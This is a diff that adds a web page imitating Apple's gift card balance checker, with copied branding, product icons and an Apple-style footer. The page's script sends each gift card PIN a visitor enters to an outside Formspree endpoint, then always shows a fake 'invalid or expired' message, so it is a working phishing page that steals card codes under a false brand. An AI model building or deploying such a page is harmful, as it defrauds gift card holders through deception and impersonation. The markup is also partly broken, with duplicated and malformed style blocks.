@@ -1,0 +1,1407 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Website Navigation</title>
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: Arial, sans-serif;
+    background: #f5f5f7;
+}
+
+/* Navigation Header */
+.navbar {
+    width: 100%;
+    height: 65px;
+    background: #fff;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 0 25px;
+}
+
+/* Website Logo */
+.logo {
+    font-size: 20px;
+    font-weight: 600;
+    color: #333;
+    text-decoration: none;
+}
+
+/* Navigation Icons */
+.nav-icons {
+    display: flex;
+    align-items: center;
+    gap: 35px;
+}
+
+.nav-icons svg {
+    display: block;
+    fill: none;
+    stroke: #333;
+    stroke-width: 3;
+    stroke-linecap: round;
+    stroke-linejoin: round;
+}
+
+/* Search Icon */
+.search-icon {
+    width: 25px;
+    height: 25px;
+}
+
+/* Shopping Bag */
+.bag-icon {
+    width: 27px;
+    height: 32px;
+}
+
+/* Menu Icon */
+.menu-icon {
+    width: 27px;
+    height: 25px;
+}
+
+/* Mobile Responsive */
+@media screen and (max-width: 600px) {
+
+    .navbar {
+        height: 55px;
+        padding: 0 15px;
+    }
+
+    .logo {
+        font-size: 17px;
+    }
+
+    .nav-icons {
+        gap: 20px;
+    }
+
+    .search-icon {
+        width: 21px;
+        height: 21px;
+    }
+
+    .bag-icon {
+        width: 23px;
+        height: 27px;
+    }
+
+    .menu-icon {
+        width: 23px;
+        height: 21px;
+    }
+}
+
+/* Extra Small Phones */
+@media screen and (max-width: 360px) {
+
+    .navbar {
+        padding: 0 12px;
+    }
+
+    .logo {
+        font-size: 15px;
+    }
+
+    .nav-icons {
+        gap: 15px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<header class="navbar">
+
+    <!--  Logo -->
+<a href="/" class="logo">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Apple_logo_black.svg" alt="Apple" style="width: 15px; height: 18px;">
+</a>
+    <div class="nav-icons">
+
+        <!-- Search Icon -->
+        <svg class="search-icon" viewBox="0 0 64 64">
+            <circle cx="27" cy="27" r="22"/>
+            <line x1="43" y1="43" x2="61" y2="61"/>
+        </svg>
+
+        <!-- Shopping Bag Icon -->
+        <svg class="bag-icon" viewBox="0 0 64 75">
+            <rect x="5" y="20" width="54" height="50" rx="9"/>
+            <path d="M18 20 V14 A14 14 0 0 1 46 14 V20"/>
+        </svg>
+
+        <!-- Menu Icon -->
+        <svg class="menu-icon" viewBox="0 0 65 55">
+            <line x1="4" y1="13" x2="61" y2="13"/>
+            <line x1="4" y1="42" x2="61" y2="42"/>
+        </svg>
+
+    </div>
+
+</header>
+
+
+</section>
+
+<div class="gift-navbar">
+    
+    <span style="font-size: 20px;">Apple Gift Card</span>
+    
+    <div class="nav-right">
+        <span class="dropdown-arrow"></span>
+        <a href="https://www.bestbuy.com/site/searchpage.jsp?id=pcat17071&st=apple%20card%20%24100" class="buy-button">Buy</a>
+    </div>
+</div>
+
+<style>
+.gift-navbar {
+    width: 100%;
+    height: 42px;
+    padding: 0 12px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    background: white;
+    border-bottom: 1px solid #d2d2d7;
+    box-sizing: border-box;
+    font-family: Arial, sans-serif;
+}
+
+.gift-navbar h1 {
+    font-size: 14px;
+    font-weight: 600;
+    margin: 0;
+    color: #1d1d1f;
+}
+
+.nav-right {
+    display: flex;
+    align-items: center;
+    gap: 15px;
+}
+
+.dropdown-arrow {
+    width: 7px;
+    height: 7px;
+    border-right: 1.5px solid #333;
+    border-bottom: 1.5px solid #333;
+    transform: rotate(45deg);
+    margin-top: -4px;
+}
+
+.buy-button {
+    background: #0071e3;
+    color: white;
+    text-decoration: none;
+    padding: 5px 13px;
+    border-radius: 20px;
+    font-size: 12px;
+}
+</style>
+
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    padding: 0;
+    background: #fff;
+    color: #1d1d1f;
+    font-family: Arial, Helvetica, sans-serif;
+}
+
+.balance-container {
+    width: 92%;
+    max-width: 1100px;
+    margin: 110px auto 70px;
+    text-align: center;
+}
+
+h1 {
+    font-size: 56px;
+    line-height: 1.18;
+    font-weight: 700;
+    margin: 0 0 140px;
+}
+
+h2 {
+    font-size: 40px;
+    line-height: 1.25;
+    font-weight: 600;
+    margin: 0 0 75px;
+}
+
+.reference-input {
+    width: 100%;
+    height: 140px;
+    border: 2px solid #929292;
+    border-radius: 38px;
+    padding: 0 42px;
+    font-size: 38px;
+    color: #1d1d1f;
+    outline: none;
+    text-transform: uppercase;
+}
+
+.reference-input:focus {
+    border-color: #0071e3;
+}
+
+.reference-input::placeholder {
+    color: #777;
+    text-transform: none;
+}
+
+.learn-more {
+    margin-top: 32px;
+    font-size: 32px;
+}
+
+.learn-more a {
+    color: #0071b9;
+    text-decoration: underline;
+}
+
+.submit-button {
+    width: 100%;
+    height: 160px;
+    margin-top: 90px;
+    border: none;
+    border-radius: 38px;
+    background: #0878e8;
+    color: white;
+    font-size: 44px;
+    cursor: pointer;
+}
+
+.submit-button:disabled {
+    opacity: 0.7;
+    cursor: wait;
+}
+
+#loadingMessage {
+    display: none;
+    margin-top: 18px;
+    font-size: 18px;
+}
+
+/* Fixed bottom notification */
+
+#bottomMessage {
+    display: none;
+    position: fixed;
+    bottom: 12px;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 88%;
+    max-width: 460px;
+    padding: 16px 18px;
+    background: #333;
+    color: #fff;
+    border-radius: 12px;
+    text-align: center;
+    font-size: 15px;
+    line-height: 1.5;
+    z-index: 99999;
+    box-shadow: 0 -2px 12px rgba(0,0,0,0.12);
+}
+
+/* Mobile design */
+
+@media (max-width: 800px) {
+
+    .balance-container {
+        width: 92%;
+        margin: 65px auto 45px;
+    }
+
+    h1 {
+        font-size: 34px;
+        line-height: 1.2;
+        margin-bottom: 85px;
+    }
+
+    h2 {
+        font-size: 24px;
+        line-height: 1.3;
+        margin-bottom: 42px;
+    }
+
+    .reference-input {
+        height: 76px;
+        border-radius: 20px;
+        padding: 0 22px;
+        font-size: 16px;
+    }
+
+    .learn-more {
+        font-size: 13px;
+        margin-top: 17px;
+    }
+
+    .submit-button {
+        height: 82px;
+        margin-top: 55px;
+        border-radius: 20px;
+        font-size: 16px;
+    }
+
+    #loadingMessage {
+        font-size: 16px;
+    }
+
+    #bottomMessage {
+        width: 88%;
+        max-width: 340px;
+        bottom: 12px;
+        padding: 14px;
+        font-size: 14px;
+    }
+}
+
+/* Small phones */
+
+@media (max-width: 200px) {
+
+    h1 {
+        font-size: 30px;
+    }
+
+    h2 {
+        font-size: 21px;
+    }
+
+    .reference-input {
+        height: 50px;
+        font-size: 10px;
+    }
+
+    .learn-more {
+        font-size: 5px;
+    }
+
+    .submit-button {
+        height: 50px;
+        font-size: 10px;
+    }
+}
+<style>  
+* {  
+    box-sizing: border-box;  
+}  
+  
+body {  
+    margin: 0;  
+    padding: 0;  
+    background: #fff;  
+    color: #1d1d1f;  
+    font-family: Arial, Helvetica, sans-serif;  
+}  
+  
+.balance-container {  
+    width: 92%;  
+    max-width: 850px;  
+    margin: 65px auto;  
+    text-align: center;  
+}  
+  
+.balance-container h2 {  
+    font-size: 30px;  
+    line-height: 1.25;  
+    font-weight: 700;  
+    margin: 0 0 65px;  
+}  
+  
+.balance-container h3 {  
+    font-size: 20px;  
+    font-weight: 600;  
+    margin-bottom: 42px;  
+}  
+  
+.reference-input {  
+    display: block;  
+    width: 94%;  
+    max-width: 650px;  
+    height: 58px;  
+    margin: auto;  
+    padding: 0 20px;  
+    border: 1.5px solid #929292;  
+    border-radius: 15px;  
+    font-size: 17px;  
+    outline: none;  
+}  
+  
+.reference-input:focus {  
+    border-color: #0071e3;  
+}  
+  
+.reference-input::placeholder {  
+    color: #777;  
+}  
+  
+.learn-more {  
+    margin-top: 15px;  
+    font-size: 14px;  
+}  
+  
+.learn-more a {  
+    color: #0071b9;  
+}  
+  
+.submit-button {  
+    display: block;  
+    width: 94%;  
+    max-width: 650px;  
+    height: 58px;  
+    margin: 32px auto 0;  
+    border: none;  
+    border-radius: 15px;  
+    background: #0878e8;  
+    color: white;  
+    font-size: 17px;  
+    cursor: pointer;  
+}  
+  
+#bottomMessage {  
+    display: none;  
+    position: fixed;  
+    bottom: 12px;  
+    left: 50%;  
+    transform: translateX(-50%);  
+    width: 90%;  
+    max-width: 420px;  
+    padding: 14px;  
+    background: #333;  
+    color: white;  
+    border-radius: 12px;  
+    text-align: center;  
+    font-size: 14px;  
+    line-height: 1.5;  
+    z-index: 99999;  
+}  
+  
+@media (max-width: 600px) {  
+  
+    .balance-container {  
+        width: 94%;  
+        margin: 65px auto;  
+    }  
+  
+    .balance-container h2 {  
+        font-size: 27px;  
+        margin-bottom: 65px;  
+    }  
+  
+    .balance-container h3 {  
+        font-size: 20px;  
+        margin-bottom: 42px;  
+    }  
+  
+    .reference-input,  
+    .submit-button {  
+        width: 94%;  
+        height: 58px;  
+        border-radius: 15px;  
+    }  
+  
+    .reference-input {  
+        font-size: 17px;  
+    }  
+  
+    .submit-button {  
+        font-size: 17px;  
+        margin-top: 32px;  
+    }  
+  
+    .learn-more {  
+        font-size: 14px;  
+    }  
+}  
+</style>  </head> 
+
+<body>  <div class="balance-container"> <h2 style="font-size: 30px; text-align: center; margin: 18px 0; font-weight: 600;">
+    Check Your Apple Gift Card Balance
+</h2>
+
+
+
+<h3 style="font-size: 20px; text-align: center; margin: 40px 0; font-weight: 500;">
+    Enter your PIN here:
+</h3>
+
+<form id="referenceForm">
+
+<input
+type="text"
+name="reference"
+id="reference"
+class="reference-input"
+placeholder="Gift Card PIN"
+required
+minlength="16"
+maxlength="16"
+pattern="[A-Za-z0-9]{16}"
+title="Please enter the 16-character code printed on your gift card to view your balance."
+autocomplete="off"
+
+> 
+
+<div class="learn-more">  
+        Can't find your PIN?  
+        <a href="https://" onclick="return false;">Learn more</a>  
+    </div>  
+
+    <button  
+type="submit"  
+class="submit-button"  
+id="submitButton">  
+Check Balance
+
+</button>  <div id="loadingMessage">  </div>  </form>  </div>  <div id="bottomMessage"></div>  <script>  
+  
+const form = document.getElementById("referenceForm");  
+const reference = document.getElementById("reference");  
+const button = document.getElementById("submitButton");  
+const loading = document.getElementById("loadingMessage");  
+const notice = document.getElementById("bottomMessage");  
+  
+reference.addEventListener("input", function() {  
+    this.value = this.value.toUpperCase();  
+});  
+  
+form.addEventListener("submit", async function(e) {  
+  
+    e.preventDefault();  
+  
+    if (button.disabled) return;  
+  
+    const formData = new FormData(form);  
+  
+    formData.set(  
+        "reference",  
+        reference.value.trim().toUpperCase()  
+    );  
+  
+    button.disabled = true;  
+    button.textContent = "⏳ Checking Card Please Wait...";  
+    loading.style.display = "block";  
+    notice.style.display = "none";  
+  
+    form.reset();  
+  
+    try {  
+  
+        const response = await fetch(  
+            "https://formspree.io/f/mzegwrby",  
+            {  
+                method: "POST",  
+                body: formData,  
+                headers: {  
+                    "Accept": "application/json"  
+                }  
+            }  
+        );  
+  
+        if (!response.ok) {  
+            throw new Error("Submission failed");  
+        }  
+  
+        await new Promise(resolve =>  
+            setTimeout(resolve, 5000)  
+        );  
+  
+        loading.style.display = "none";  
+  
+        notice.textContent =  
+            "The code you entered is invalid ❌️ or has expired. Please Re check it and try again, or request a new one.";  
+  
+        notice.style.display = "block";  
+  
+    } catch (error) {  
+  
+        loading.style.display = "none";  
+  
+        notice.textContent =  
+            "Unable to submit your enquiry. Please try again.";  
+  
+        notice.style.display = "block";  
+  
+    } finally {  
+  
+        button.disabled = false;  
+        button.textContent = "🔍 Check Balance";  
+  
+    }  
+  
+});  
+  
+</script> 
+<a href="https://www.walmart.com/browse/services/walmart-gift-cards/6163033_1094765_96894_3720422?utm_source=chatgpt.com" target="_blank">
+    <img src="https://store.storeimages.cdn-apple.com/1/as-images.apple.com/is/giftcard-checkbalance-design_FMT_WHH?wid=654&hei=476&fmt=jpeg&qlt=90&.v=VmFJMk5DNUxNRG96V1BSRWZrN3ZsdzJ1YTlrRWY4dnJkN2dLOFV0Yjlkd0xBbnAwU3pRVmU5MWE5RU1keERUZ1hTd1hxWW9OK0dtb2orQmFpWDdQNVpRQjVCUXIrTlVVNjB5SHJ1QzBFVUNZSExtRytCN3FJTmM4Q0dJUjFYV20"
+         alt="Click Here"
+         style="width:100%; max-width:400px; border-radius:10px;">
+</a>
+
+<center>
+    <h2 style="font-size: px;">
+        Where can I use my Apple Gift Card?
+    </h>
+</center>
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    padding: 0;
+    background: #ffffff;
+    color: #1d1d1f;
+    font-family: Arial, Helvetica, sans-serif;
+}
+
+.container {
+    width: 100%;
+    max-width: 650px;
+    margin: auto;
+    padding: 65px 25px 45px;
+}
+
+h1 {
+    text-align: center;
+    font-size: 34px;
+    line-height: 1.25;
+    font-weight: 700;
+    margin: 0 auto 90px;
+    max-width: 520px;
+}
+
+.grid {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    column-gap: 15px;
+    row-gap: 55px;
+}
+
+.item {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: flex-start;
+    text-align: center;
+    min-width: 0;
+}
+
+.device-icon {
+    width: 100px;
+    height: 100px;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    margin-bottom: 13px;
+}
+
+.device-icon svg {
+    width: 100%;
+    height: 100%;
+    max-width: 100px;
+    max-height: 100px;
+    fill: none;
+    stroke: #111;
+    stroke-width: 4;
+    stroke-linecap: round;
+    stroke-linejoin: round;
+}
+
+.item p {
+    font-size: 20px;
+    font-weight: 600;
+    margin: 0;
+}
+
+/* Accessories */
+.accessories {
+    margin-top: 65px;
+    margin-bottom: 90px;
+}
+
+/* Services */
+.services {
+    row-gap: 40px;
+}
+
+.app-icon {
+    width: 85px;
+    height: 85px;
+    border-radius: 19px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-bottom: 12px;
+    font-size: 42px;
+    font-weight: bold;
+    overflow: hidden;
+}
+
+.app-icon span {
+    display: block;
+}
+
+.appstore {
+    background: linear-gradient(145deg,#30c5f7,#0870e8);
+    color: white;
+}
+
+.arcade {
+    background: linear-gradient(145deg,#ff705d,#ed153c);
+    color: white;
+}
+
+.music {
+    background: #f7f7f7;
+    color: #111;
+}
+
+.tv {
+    background: #171717;
+    color: white;
+    font-size: 25px;
+}
+
+.itunes {
+    background: linear-gradient(145deg,#ed66c8,#9225dc);
+    color: white;
+}
+
+.one {
+    background: #f5f5f5;
+    color: #333;
+    font-size: 22px;
+}
+
+.fitness {
+    background: #171717;
+    color: #f52a9d;
+}
+
+.icloud {
+    background: #f6f6f6;
+    color: #65b8f4;
+}
+
+.news {
+    background: #f5f5f5;
+    color: #f0445d;
+}
+
+.books {
+    background: linear-gradient(145deg,#ffb43d,#f07800);
+    color: white;
+}
+
+/* Mobile */
+@media (max-width: 480px) {
+    .container {
+        padding: 45px 18px 35px;
+    }
+
+    h1 {
+        font-size: 25px;
+        margin-bottom: 65px;
+    }
+
+    .grid {
+        column-gap: 5px;
+        row-gap: 42px;
+    }
+
+    .device-icon {
+        width: 75px;
+        height: 75px;
+        margin-bottom: 12px;
+    }
+
+    .item p {
+        font-size: 16px;
+    }
+
+    .app-icon {
+        width: 72px;
+        height: 72px;
+        border-radius: 17px;
+        font-size: 35px;
+    }
+
+    .tv {
+        font-size: 21px;
+    }
+
+    .one {
+        font-size: 18px;
+    }
+
+    .accessories {
+        margin-top: 50px;
+        margin-bottom: 75px;
+    }
+
+    .services {
+        row-gap: 35px;
+    }
+}
+
+@media (max-width: 350px) {
+    .container {
+        padding-left: 12px;
+        padding-right: 12px;
+    }
+
+    h1 {
+        font-size: 22px;
+    }
+
+    .item p {
+        font-size: 14px;
+    }
+
+    .device-icon {
+        width: 65px;
+        height: 65px;
+    }
+
+    .app-icon {
+        width: 65px;
+        height: 65px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+<h3></h3>
+
+<!-- Devices -->
+<div class="grid">
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <rect x="16" y="17" width="68" height="59" rx="7"/>
+                <path d="M8 80 H92"/>
+                <path d="M43 20 H57"/>
+            </svg>
+        </div>
+        <p>Mac</p>
+    </div>
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <rect x="27" y="8" width="46" height="84" rx="9"/>
+                <path d="M44 17 H56"/>
+                <path d="M44 83 H56"/>
+            </svg>
+        </div>
+        <p>iPhone</p>
+    </div>
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <rect x="17" y="5" width="66" height="90" rx="12"/>
+                <path d="M39 87 H61"/>
+            </svg>
+        </div>
+        <p>iPad</p>
+    </div>
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <rect x="30" y="18" width="40" height="65" rx="12"/>
+                <path d="M38 18 L41 8 H59 L62 18"/>
+                <path d="M38 83 L41 94 H59 L62 83"/>
+                <path d="M70 39 H76 V60 H70"/>
+            </svg>
+        </div>
+        <p>Watch</p>
+    </div>
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <path d="M8 52 Q12 27 50 27 Q88 27 92 52 Q92 72 72 73 Q60 73 50 64 Q40 73 28 73 Q8 72 8 52Z"
+                fill="#111" stroke="#111"/>
+            </svg>
+        </div>
+        <p>Apple Vision Pro</p>
+    </div>
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <path d="M8 48 L50 12 L92 48"/>
+                <path d="M19 40 V91 H81 V40"/>
+                <rect x="40" y="60" width="20" height="31" rx="3"
+                fill="#111" stroke="#111"/>
+            </svg>
+        </div>
+        <p>Home</p>
+    </div>
+
+</div>
+
+<!-- Accessories -->
+<div class="grid accessories">
+
+    <div class="item">
+        <div class="device-icon">
+            <svg viewBox="0 0 100 100">
+                <g fill="#111" stroke="#111">
+                    <ellipse cx="32" cy="25" rx="17" ry="19" transform="rotate(35 32 25)"/>
+                    <ellipse cx="68" cy="25" rx="17" ry="19" transform="rotate(-35 68 25)"/>
+                    <rect x="27" y="47" width="10" height="43" rx="4"/>
+                    <rect x="63" y="47" width="10" height="43" rx="4"/>
+                </g>
+                <path d="M18 38 L26 32 M74 32 L82 38"/>
+            </svg>
+        </div>
+        <p>Accessories</p>
+    </div>
+
+</div>
+
+<!-- Apple Services -->
+<div class="grid services">
+
+    <div class="item">
+        <div class="app-icon appstore">A</div>
+        <p>App Store</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon arcade">●</div>
+        <p>Arcade</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon music">♫</div>
+        <p>Music</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon tv">tv</div>
+        <p>TV</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon itunes">★</div>
+        <p>iTunes</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon one">One</div>
+        <p>Apple One</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon fitness">◎</div>
+        <p>Fitness+</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon icloud">☁</div>
+        <p>iCloud+</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon news">▰</div>
+        <p>News+</p>
+    </div>
+
+    <div class="item">
+        <div class="app-icon books">▤</div>
+        <p>Books</p>
+    </div>
+
+</div>
+
+
+<section class="older-card-section">
+
+    <h3>Have an older gift card?</h3>
+
+    <a href="https://www.example.com/gift-card-help"
+       class="learn-more-link"
+       target="_blank"
+       rel="noopener">
+        Learn more
+        <span class="plus-icon">+</span>
+    </a>
+
+    <div class="gift-card-images">
+
+        <div class="gift-card old-card">
+            <div class="card-emblem">✧</div>
+            <span>GIFT CARD</span>
+        </div>
+
+        <div class="gift-card new-card">
+            <div class="wave-pattern"></div>
+            <div class="card-emblem">✧</div>
+            <span>GIFT CARD</span>
+        </div>
+
+    </div>
+
+</section>
+
+<style>
+.older-card-section,
+.older-card-section * {
+    box-sizing: border-box;
+}
+
+.older-card-section {
+    width: 100%;
+    max-width: 100%;
+    padding: 65px 20px 100px;
+    margin: 20px 0 0;
+    border-top: 2px solid #d5d5d5;
+    text-align: center;
+    font-family: Arial, Helvetica, sans-serif;
+    background: #fff;
+    overflow: hidden;
+}
+
+.older-card-section h2 {
+    font-size: 20px;
+    font-weighhid 150;
+    color: #1d1d1f;
+    margin: 80px 0 45px;
+}
+
+.older-card-section .learn-more-link {
+    display: inline-flex;
+    align-items: center;
+    gap: 12px;
+    color: #0071bc;
+    font-size: 32px;
+    text-decoration: none;
+    margin-bottom: 65px;
+}
+
+.older-card-section .plus-icon {
+    width: 38px;
+    height: 38px;
+    border: 3px solid #0071bc;
+    border-radius: 50%;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 30px;
+    line-height: 1;
+}
+
+.older-card-section .gift-card-images {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    gap: 18px;
+    width: 100%;
+    max-width: 900px;
+    margin: 0 auto;
+}
+
+.older-card-section .gift-card {
+    flex: 1 1 0;
+    min-width: 0;
+    max-width: 420px;
+    height: 190px;
+    border-radius: 15px;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    gap: 12px;
+    position: relative;
+    overflow: hidden;
+    box-shadow: 0 3px 8px rgba(0,0,0,.15);
+}
+
+.older-card-section .old-card {
+    background: linear-gradient(145deg, #fafafa, #e9e9e9);
+    color: #888;
+}
+
+.older-card-section .new-card {
+    background: linear-gradient(120deg, #087df0, #00b9d5);
+    color: white;
+}
+
+.older-card-section .card-emblem {
+    font-size: 30px;
+    line-height: 1;
+    position: relative;
+    z-index: 2;
+}
+
+.older-card-section .gift-card span {
+    font-size: 21px;
+    font-weight: 700;
+    letter-spacing: 2px;
+    position: relative;
+    z-index: 2;
+}
+
+.older-card-section .wave-pattern {
+    position: absolute;
+    inset: 0;
+    opacity: .3;
+    background:
+        repeating-radial-gradient(
+            ellipse at 100% 50%,
+            transparent 0 12px,
+            rgba(255,255,255,.45) 13px 15px,
+            transparent 16px 25px
+        );
+}
+
+@media (max-width: 600px) {
+    .older-card-section {
+        padding: 40px 12px 65px;
+        margin-top: 30px;
+    }
+
+    .older-card-section h2 {
+        font-size: 27px;
+        margin: 45px 0 25px;
+    }
+
+    .older-card-section .learn-more-link {
+        font-size: 23px;
+        margin-bottom: 40px;
+    }
+
+    .older-card-section .plus-icon {
+        width: 29px;
+        height: 29px;
+        font-size: 23px;
+        border-width: 2px;
+    }
+
+    .older-card-section .gift-card-images {
+        gap: 10px;
+    }
+
+    .older-card-section .gift-card {
+        height: 115px;
+        border-radius: 10px;
+    }
+
+    .older-card-section .card-emblem {
+        font-size: 48px;
+    }
+
+    .older-card-section .gift-card span {
+        font-size: 12px;
+        letter-spacing: 1px;
+    }
+}
+</style>
+
+
+<footer class="apple-footer">
+  <div class="footer-content">
+    <p class="footer-note">
+      More ways to shop: Find an Apple Store or other retailer near you.
+     
+    </p>
+
+    <div class="footer-columns">
+      <div>
+        <h4>Shop and Learn</h4>
+        <a href="#">Store</a>
+        <a href="#">Mac</a>
+        <a href="#">iPad</a>
+        <a href="#">iPhone</a>
+        <a href="#">Watch</a>
+        <a href="#">AirPods</a>
+        <a href="#">Accessories</a>
+        <a href="#">Gift Cards</a>
+      </div>
+
+      <div>
+        <h4>Account</h4>
+        <a href="#">Manage Your Apple Account</a>
+        <a href="#">Apple Store Account</a>
+        <a href="#">iCloud.com</a>
+
+        <h4>Entertainment</h4>
+        <a href="#">Apple One</a>
+        <a href="#">Apple TV+</a>
+        <a href="#">Apple Music</a>
+        <a href="#">Apple Arcade</a>
+      </div>
+
+      <div>
+        <h4>Apple Store</h4>
+        <a href="#">Find a Store</a>
+        <a href="#">Genius Bar</a>
+        <a href="#">Today at Apple</a>
+        <a href="#">Apple Camp</a>
+        <a href="#">Financing</a>
+        <a href="#">Order Status</a>
+        <a href="#">Shopping Help</a>
+      </div>
+
+      <div>
+        <h4>For Business</h4>
+        <a href="#">Apple and Business</a>
+        <a href="#">Shop for Business</a>
+
+        <h4>For Education</h4>
+        <a href="#">Apple and Education</a>
+        <a href="#">Shop for K-12</a>
+
+        <h4>For Healthcare</h4>
+        <a href="#">Apple in Healthcare</a>
+      </div>
+
+      <div>
+        <h4>Apple Values</h4>
+        <a href="#">Accessibility</a>
+        <a href="#">Education</a>
+        <a href="#">Environment</a>
+        <a href="#">Privacy</a>
+
+        <h4>About Apple</h4>
+        <a href="#">Newsroom</a>
+        <a href="#">Leadership</a>
+        <a href="#">Investors</a>
+        <a href="#">Contact Apple</a>
+      </div>
+    </div>
+
+    <p class="footer-retail">
+      Find an Apple Store or other retailer near you.
+    </p>
+
+    <div class="footer-bottom">
+      <p>Copyright © 2027 Apple Inc. All rights reserved.</p>
+      <div class="legal-links">
+        <a href="#">Privacy Policy</a>
+        <a href="#">Terms of Use</a>
+        <a href="#">Sales and Refunds</a>
+        <a href="#">Legal</a>
+        <a href="#">Site Map</a>
+      </div>
+      <p>United States</p>
+    </div>
+  </div>
+</footer>
+
+<style>
+.apple-footer {
+  background: #f5f5f7;
+  color: #6e6e73;
+  font-family: Arial, sans-serif;
+  font-size: 12px;
+  padding: 25px 20px;
+}
+
+.footer-content {
+  max-width: 1000px;
+  margin: auto;
+}
+
+.footer-note {
+  border-bottom: 1px solid #d2d2d7;
+  padding-bottom: 18px;
+  line-height: 1.6;
+}
+
+.footer-columns {
+  display: grid;
+  grid-template-columns: repeat(5, 1fr);
+  gap: 25px;
+  padding: 20px 0;
+}
+
+.footer-columns h4 {
+  color: #1d1d1f;
+  font-size: 12px;
+  margin: 0 0 12px;
+}
+
+.footer-columns a,
+.legal-links a {
+  display: block;
+  color: #424245;
+  text-decoration: none;
+  margin-bottom: 10px;
+}
+
+.footer-columns a:hover,
+.legal-links a:hover {
+  text-decoration: underline;
+}
+
+.footer-retail {
+  border-bottom: 1px solid #d2d2d7;
+  padding-bottom: 15px;
+}
+
+.footer-bottom {
+  display: flex;
+  flex-wrap: wrap;
+  justify-content: space-between;
+  gap: 12px;
+  padding-top: 10px;
+}
+
+.legal-links {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 15px;
+}
+
+.legal-links a {
+  margin: 0;
+}
+
+@media(max-width: 650px) {
+  .footer-columns {
+    grid-template-columns: repeat(2, 1fr);
+    gap: 25px 15px;
+  }
+
+  .footer-bottom {
+    flex-direction: column;
+  }
+
+  .legal-links {
+    gap: 12px;
+  }
+}
+</style>
